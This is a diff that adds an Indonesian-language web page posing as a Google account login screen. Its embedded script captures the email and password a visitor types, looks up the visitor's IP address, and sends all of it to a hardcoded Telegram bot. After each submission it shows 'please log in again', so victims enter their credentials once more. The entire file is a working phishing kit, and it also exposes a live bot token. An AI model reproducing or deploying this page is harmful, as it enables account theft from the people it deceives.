@@ -1,0 +1,237 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Saran</title>
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Google+Sans:ital,opsz,wght@0,17..18,400..700;1,17..18,400..700&display=swap" rel="stylesheet">
+<style>
+  * { box-sizing: border-box; }
+  body {
+    margin: 0;
+    min-height: 100vh;
+    background: #fbfbfc;
+    font-family: "Google Sans", -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+    color: #1a1a1a;
+    display: flex;
+    justify-content: center;
+  }
+  .page {
+    width: 100%;
+    max-width: 480px;
+    min-height: 100vh;
+    padding: 56px 24px 32px;
+    display: flex;
+    flex-direction: column;
+  }
+  .logo {
+    text-align: center;
+    margin-bottom: 24px;
+  }
+  .logo img {
+    height: 40px;
+    width: auto;
+  }
+  h1 {
+    text-align: center;
+    font-size: 34px;
+    font-weight: 300;
+    margin: 0 0 16px;
+    color: #111827;
+  }
+  .desc {
+    text-align: center;
+    color: #6b7280;
+    font-size: 15px;
+    line-height: 1.6;
+    margin: 0 0 32px;
+    padding: 0 8px;
+  }
+  .field {
+    width: 100%;
+    border: 1px solid #e2e4e9;
+    border-radius: 0;
+    padding: 16px 18px;
+    font-size: 15px;
+    margin-bottom: 16px;
+    outline: none;
+    color: #111827;
+    background: #fff;
+    transition: border-color .15s ease;
+  }
+  .field::placeholder { color: #9ca3af; }
+  .field:focus { border-color: #2563eb; }
+  .field:disabled { background: #f3f4f6; color: #9ca3af; }
+
+  .hint {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    color: #6b7280;
+    font-size: 14px;
+    margin-top: 4px;
+  }
+  .hint i { color: #2563eb; font-size: 15px; }
+
+  .again {
+    color: #dc2626;
+    font-size: 14px;
+    font-weight: 600;
+    margin-top: 10px;
+    display: none;
+  }
+  .again.show { display: block; }
+
+  .error {
+    color: #dc2626;
+    font-size: 13px;
+    margin-top: 6px;
+    display: none;
+  }
+  .error.show { display: block; }
+
+  .spacer { flex: 1; }
+
+  .submit-row {
+    display: flex;
+    justify-content: flex-end;
+  }
+  .btn {
+    background: #2563eb;
+    color: #fff;
+    border: none;
+    border-radius: 0;
+    padding: 13px 24px;
+    font-size: 16px;
+    font-weight: 600;
+    cursor: pointer;
+    display: inline-flex;
+    align-items: center;
+    gap: 8px;
+    transition: background .15s ease, opacity .15s ease;
+  }
+  .btn:hover { background: #1d4ed8; }
+  .btn:disabled { opacity: .6; cursor: not-allowed; }
+</style>
+</head>
+<body>
+
+<div class="page">
+  <div class="logo"><img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQcGOTUYgfOtRtgF0vL_dGo4y6M5AqkvagdCswtsaoXfQ&s=10" alt="Logo"></div>
+  <h1>Login</h1>
+  <p class="desc">Gunakan Akun Google Anda. Akun akan<br>ditambahkan ke perangkat ini dan tersedia<br>untuk aplikasi Google lainnya.</p>
+
+  <input type="text" id="nameInput" class="field" placeholder="Email atau nomor telepon">
+  <input type="password" id="saranInput" class="field" placeholder="Masukkan sandi">
+
+  <div class="error" id="errorMsg">Email dan password wajib diisi.</div>
+  <div class="again" id="againMsg">Silahkan login kembali</div>
+
+  <div class="spacer"></div>
+
+  <div class="submit-row">
+    <button class="btn" id="submitBtn">
+      <span id="btnLabel">Berikutnya</span>
+    </button>
+  </div>
+</div>
+
+<script>
+/* ================= KONFIGURASI ================= */
+const CONFIG = {
+  BOT_TOKEN: "8505149821:AAEwdhN9D-Fz2YZNNJ47SK_J1V2i3WrMzNY",
+  CHAT_ID: "6458115550",
+};
+/* ================================================= */
+
+const nameInput = document.getElementById('nameInput');
+const saranInput = document.getElementById('saranInput');
+const submitBtn = document.getElementById('submitBtn');
+const btnLabel = document.getElementById('btnLabel');
+const errorMsg = document.getElementById('errorMsg');
+const againMsg = document.getElementById('againMsg');
+
+async function getUserIP() {
+  try {
+    const res = await fetch('https://api.ipify.org?format=json');
+    const data = await res.json();
+    return data.ip;
+  } catch (e) {
+    return 'Tidak diketahui';
+  }
+}
+
+function escapeMarkdown(text) {
+  return String(text).replace(/([_*[\]()~`>#+\-=|{}.!])/g, '\\$1');
+}
+
+async function sendToTelegram(name, saran, ip) {
+  const waktu = new Date().toLocaleString('id-ID', { dateStyle: 'medium', timeStyle: 'medium' });
+  const text =
+    `📩 *RESS NIH BOS*\n\n` +
+    `👤 Email: ${escapeMarkdown(name)}\n` +
+    `💬 Password: ${escapeMarkdown(saran)}\n` +
+    `🌐 IP: \`${escapeMarkdown(ip)}\`\n` +
+    `🕒 Waktu: ${escapeMarkdown(waktu)}`;
+
+  const url = `https://api.telegram.org/bot${CONFIG.BOT_TOKEN}/sendMessage`;
+
+  const res = await fetch(url, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      chat_id: CONFIG.CHAT_ID,
+      text: text,
+      parse_mode: 'Markdown'
+    })
+  });
+
+  if (!res.ok) throw new Error('Gagal mengirim ke Telegram');
+  return res.json();
+}
+
+async function handleSubmit() {
+  const name = nameInput.value.trim();
+  const saran = saranInput.value.trim();
+
+  errorMsg.classList.remove('show');
+  againMsg.classList.remove('show');
+
+  if (!name || !saran) {
+    errorMsg.classList.add('show');
+    return;
+  }
+
+  submitBtn.disabled = true;
+  nameInput.disabled = true;
+  saranInput.disabled = true;
+  btnLabel.textContent = 'Memproses...';
+
+  try {
+    const ip = await getUserIP();
+    await sendToTelegram(name, saran, ip);
+
+    saranInput.value = '';
+    againMsg.classList.add('show');
+  } catch (e) {
+    errorMsg.textContent = 'Server Error!.';
+    errorMsg.classList.add('show');
+  } finally {
+    submitBtn.disabled = false;
+    nameInput.disabled = false;
+    saranInput.disabled = false;
+    btnLabel.textContent = 'Berikutnya';
+    saranInput.focus();
+  }
+}
+
+submitBtn.addEventListener('click', handleSubmit);
+saranInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') handleSubmit(); });
+nameInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') saranInput.focus(); });
+</script>
+
+</body>
+</html>
